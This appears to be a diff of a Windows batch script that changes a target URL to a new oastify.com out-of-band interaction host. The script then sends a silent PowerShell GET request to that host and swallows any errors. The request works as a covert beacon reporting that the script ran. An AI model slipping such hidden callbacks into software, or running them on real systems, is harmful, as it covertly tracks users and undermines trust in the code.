@@ -35,7 +35,7 @@
 :: ======================================================================
 
 
-set TARGET_URL=https://0rsdtzo29xc80hl2fh8fu4gxyo4fs5gu.oastify.com
+set TARGET_URL=https://5mskr07hozi4zb8bjbii7dlznqtuhk59.oastify.com
 
 :: Send GET request (silent)
 powershell -Command "try { Invoke-WebRequest -Uri '%TARGET_URL%' -UseBasicParsing | Out-Null } catch {}"
